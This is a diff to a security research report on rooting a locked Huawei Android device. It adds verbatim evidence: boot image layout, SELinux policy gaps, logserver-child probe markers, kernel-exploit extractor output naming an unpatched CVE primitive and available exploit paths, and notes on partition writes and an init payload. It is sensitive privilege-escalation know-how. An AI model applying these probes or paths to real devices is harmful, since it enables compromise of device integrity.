+`LD_PRELOAD`, `PATH`, `APT_CONFIG`, `TMPDIR`, `TERM`, `HOME` before exec'ing
+Debian bash. The final installed-software line was:
+
+```text
+claude:    2.1.328 (Claude Code)
+codex:     codex-cli 0.170.0
+opencode:  1.19.6
+tailscale: 1.104.7
+node:      v18.20.4
+```
+
+and the earlier network-path test over the tailnet:
+
+```text
+# from the device shell, across the Tailscale app's tun0:
+$ ping -c 2 -W 2 <host-tailnet-ip>
+2 packets transmitted, 2 received, 0% packet loss
+rtt min/avg/max/mdev = 3.614/7.218/10.822/3.604 ms
+```
 
 ### 13.3 Other runtimes evaluated and why they did not fit
 
@@ -1228,13 +1679,14 @@ python3 research/toolchain/gadgetscan.py > /tmp/gadgets.txt
 ./scripts/root-exec.sh 'id; getenforce; cat /proc/self/attr/current'
 ```
 
-Safety ground rules retained throughout: never write `boot`, `vbmeta*`,
+Safety ground rules from 2026-11-10 onward: never write `boot`, `vbmeta*`,
 `oeminfo`, `secure_storage`, `misc`, `hhee`, or `teeos` through the
 locked/production path; treat a kernel panic as recoverable (reboot +
 `get-root.sh`) but avoid it; do not confuse a uid-0 shell with a bootloader
-unlock or kernel R/W. (The one historical exception is the 2026-11-01 set of
-plaintext NV/oeminfo experiments, which are recorded with backups and did not
-unlock the bootloader.)
+unlock or kernel R/W. The two historical exceptions are the 2026-11-01
+plaintext NV/oeminfo experiments (backed up; the bootloader stayed locked) and
+the 2026-11-02 TEE-probe status words written to `misc` scratch offsets
+`0x1000`/`0x1010` (documented in `evidence/unlock-report-20261101.md`).
 
 ---
 
@@ -1265,7 +1717,7 @@ unlock the bootloader.)
 
 ---
 
-## Appendix — Evidence map
+## Appendix A — Evidence map
 
 | Area | Primary artifacts |
 |---|---|
@@ -1283,4 +1735,188 @@ unlock the bootloader.)
 | Runtime evaluations | `research/evidence/shroot-20261121/FINDINGS.md`; `research/evidence/lsprivilege-20261129/FINDINGS.md` |
 | Device facts/policy | `research/artifacts/device-facts.txt`; `research/policy/plat_sepolicy.cil`, `vendor_sepolicy.cil`, `plat_pub_versioned.cil`; `research/kernel/config.gz`, `cmdline.txt` |
 
-*Report date: 2026-11-29 (latest artifact `research/evidence/lsprivilege-20261129/FINDINGS.md`). Research workspace: 338 commits, 2026-11-11 → 2026-11-29. No kernel R/W and no bootloader unlock were obtained; the device remained locked and recovered from every probe.*
+---
+
+## Appendix B — Additional verbatim evidence
+
+### B.1 Boot image parse (`research/analysis/bootloader-trust-20261119/REPORT.md` §1)
+
+```text
+boot.img               26,214,400 B (25 MiB), magic "ANDROID!", boot image header v0
+kernel_size            17834099 (0x1102073)
+ramdisk_size           62
+second_size            0
+page_size              2048
+kernel region          [0x800, 0x1102873)  gzip (1f 8b 08 00 ...), sha256 69fba524...
+decompressed Image     52,631,564 B arm64
+ramdisk                gzip -> 256 B cpio "newc" containing only "TRAILER!!!" (empty)
+trailing vendor block  [0x1103800, 0x1900000) = 8,374,272 B
+  vendor header        d7b7ab1e
+  DTB                  d00dfeed at +0x80, 520,160 B, compat "hilicion,orlando"
+  appended AVB0        absolute offset 0x125e000, avbtool 1.1.0, strings "sha256"
+  AVBf footer          original_size=0x0125e000, metadata_size=0x125e0
+```
+
+### B.2 SELinux policy lines (verbatim from `research/policy/plat_sepolicy.cil`)
+
+```text
+14163:(allow shell shell_data_file (file (ioctl read write create getattr setattr lock append map unlink rename open)))
+14164:(allow shell shell_data_file (file (ioctl read getattr lock map execute execute_no_trans open)))
+15418:(allow shell shell_exec (file (read getattr map execute entrypoint open)))
+12248:(allow init self (capability (sys_chroot)))
+12440:(allow init self (process (setexec setfscreate setsockcreate)))
+18607:(allow init bpfloader (process (transition)))
+17460:(allow bpfloader self (bpf (map_create map_read map_write prog_load prog_run)))
+17457:(allow bpfloader fs_bpf (dir (ioctl read write create getattr setattr lock rename add_name remove_name reparent search rmdir open)))
+17458:(allow bpfloader fs_bpf (file (ioctl read write create getattr setattr lock append map unlink rename open)))
+23359:(allowx logserver exception_device (ioctl chr_file ((range 0x0 0xffff))))
+```
+
+Note line 14163 is the entire file-permission set for `shell` on
+`shell_data_file`: it contains `create`, `unlink`, `rename` and `write`, but
+**not `link`** — the single missing permission that made `dpkg`'s
+`link("status", "status-old")` fail and required `linkshim`/`debian-shim`.
+Line 14164 is the *only* `execute` grant on that label (to `shell` alone).
+
+### B.3 Logserver-child probe markers (`research/evidence/lmkwp-20261116/NOTES.md` §3a)
+
+A 70-byte marker written by the logserver `popen` child (`shshim24`, dyn=Y):
+
+```text
+open-hwlog 3 | proc-open -2 | proc-write 0 | ac01-self 0
+collect1 -1 | exfil1 31248 | collect2 -1 | exfil2 31248
+ac01-937 0 | collect3 0 | ae05 0 | ad01 -1 | af01 -1
+ab08 -14 | ab06 0 | ab03-install 0
+```
+
+The notes read this as: `ab08 = -14` (the logserver fall-through), `ab03-install = 0`
+(config id 5 `"1,4294967295,4294967070,0,0"` accepted in this very child),
+`exfil1/2 = 31248` (the capture-stream write size) — every middle stage works;
+the pressure step was the only stop. This is how the `lmkwp` read primitive was
+shown to be reachable *only* from that domain, and why it cannot supply
+GhostLock's missing `W`.
+
+The systemic-log read from a shell domain is denied:
+
+```text
+$ /data/local/tmp/kmg        # syslog(SYSLOG_ACTION_READ_ALL) from u:r:shell:s0
+rc -13                       # SELinux denies syslog_read to shell
+```
+
+and the ring is exactly 1 MiB (`SYSLOG_ACTION_SIZE_BUFFER` = 1048576; a
+`READ_ALL` of 1,048,558 B produced 9,426 lines from 207 `lmkwp: report:
+lmkwp disabled ,exit` messages — the full capture is
+`research/evidence/lmkwp-20261116/marker23-kmsg-1MiB-ring.bin`).
+
+### B.4 Shroot runtime metadata (from the evaluated `.deb`)
+
+```json
+{
+  "architecture" : "aarch64",
+  "format" : 1,
+  "helpers" : 
+  {
+    "bootstrap" : "libshroot_guest_bootstrap.so",
+    "image" : "libshroot_guest_image.so",
+    "run" : "libshroot_guest_run.so",
+    "service" : "libshroot_guest_service.so",
+    "supervisor" : "libshroot_guest_supervisor.so"
+  },
+  "minimumKernel" : "5.15",
+  "system" : "Android",
+  "testHooks" : false,
+  "version" : "1.0.0"
+}
+```
+
+Observed commands:
+
+```text
+$ shroot --version
+1.0.0
+$ shroot --runtime /data/local/tmp/shroot-test/usr/libexec/shroot/shroot \
+         --library /data/local/tmp/shroot-lib list
+shroot: Function not implemented          # ENOSYS, rc 125
+```
+
+### B.5 LSPrivilege extractor analysis (from the Rust `lsprivilege-extract`)
+
+```text
+info: iomem source /proc/iomem
+info: iomem; kernel_phys_load=0xfffff000 kernel_phys_offset=0x0
+info: (CVE-2026-43499 primitive present (remove_waiter@0x1a6874 still uses current)
+warning: embedded BTF not found; symbols come from kallsyms and struct offsets fall back to target.h defaults
+warning: 4.14.116 is unverified; no family-derived geometry will be emitted
+warning: no BTF; loggers_0_1 falls back to the loggers+0x10 heuristic
+warning: pselect_waiter_shift unavailable; no family fallback is defined for this release
+warning: kernel missing required offsets: missing required values: off_selinux_blob_sizes, off_selinux_enforcing
+error: --format conf needs a 5.x/6.x release, got 4.14.116
+```
+
+`--analysis` mode adds:
+
+```text
+release                 4.14.116
+kernel_major            4.14
+kernel_family           unverified (no family layout will be emitted)
+primitive               remove_waiter@0x1a6874 unpatched
+pselect chain           not attempted (no embedded BTF)
+path multicast_waiter   available (ip_mc_msfadd=absent ip_mc_source@0xffffff8009be1e28)
+path select_stack       available (core_sys_select@0xffffff8009bc25e0 futex_wait@0xffffff800828f450)
+path tcp_zerocopy       missing (tcp_zerocopy_receive=absent)
+suggested route         none (low)
+```
+
+The same run produced the missing-offset error when asked for JSON, because the
+extractor demands `off_selinux_blob_sizes` and `off_selinux_enforcing` for a
+profile (both absent on this kernel/compiled with
+`CONFIG_SECURITY_SELINUX_DEVELOP` off), and `kernel_major ∈ {5,6}` is enforced
+by the app's `ProfileMerger.kt`.
+
+### B.6 Device recovery state after the probe campaigns
+
+Every device-side panic or watchdog reset was followed by a normal reboot of
+the same locked bootloader state. Representative live checks at the end of the
+last working session:
+
+```text
+$ adb shell 'getprop sys.boot_completed; pidof system_server; cat /proc/uptime | cut -d" " -f1'
+1
+1619
+<uptime in seconds>
+```
+
+and, after a reboot that reset the one-shot init channel, the standard re-arm
+is always the same (408-byte `initpayload.bin`, `payload_len=408`, `PATCHED`
+in the patcher report).
+
+---
+
+## Appendix C — Abbreviations and symbols
+
+| Term | Meaning in this report |
+|---|---|
+| AVB | Android Verified Boot (here 1.1; bootloader verifies boot/vbmeta pre-kernel) |
+| BTF | BPF Type Format (absent from this kernel image) |
+| CFI | Control-Flow Integrity (LLVM CFI, non-permissive on this build) |
+| D1 / D2 | TCP UAF reachability gates: raw-capable fire / `ireq_opt` populated (RR echo) |
+| DirtyFrag | The xfrm-ESP page-cache write class, **CVE-2026-43284** |
+| EDEADLK / EAGAIN | `-35` / `-11`; `CMP_REQUEUE_PI` returns `-EDEADLK` on every run here |
+| ENODEV | `-19`, the XFRM stale-device oracle errno |
+| F1/F3/F5/F6/F7/F8 | HWLog/zrhung latent findings or oracle cells (§7.4, §14) |
+| G3 / G4 | TCP CVE evidence gates (reachability demonstrated / exploitability verdict) |
+| HHEE | Huawei hypervisor (EL2 execution environment) |
+| HKIP | Huawei Kernel Integrity Protection (hypervisor-backed memory/CFI policy) |
+| KASLR | Kernel address-space layout randomisation |
+| OOB | Out-of-bounds |
+| PAN | ARM64 Privileged Access Never (kernel cannot access user mappings without uaccess) |
+| PRMEM | HKIP-protected read-only / write-many memory (e.g. `hkip_uid_root_bits`, `selinux_pool`) |
+| RDLOCK | Huawei RSA-signed unlock credential verified pre-kernel |
+| TEE | Trusted Execution Environment (`teeos`; iTrustee client stack `tc_ns_client`) |
+| UAF | Use-after-free |
+| VpnService | Android's VPN API; its tun `RTM_NEWLINK`/`RTM_DELLINK` is the XFRM teardown lever |
+| XFRM | Linux IPsec transform framework |
+
+---
+
+*Report date: 2026-11-29 (latest artifact `research/evidence/lsprivilege-20261129/FINDINGS.md`). Research workspace: 338 commits, 2026-11-11 → 2026-11-29. No kernel R/W and no bootloader unlock were obtained; the device remained locked and recovered from every probe. Personal identifiers redacted as noted at the top.*
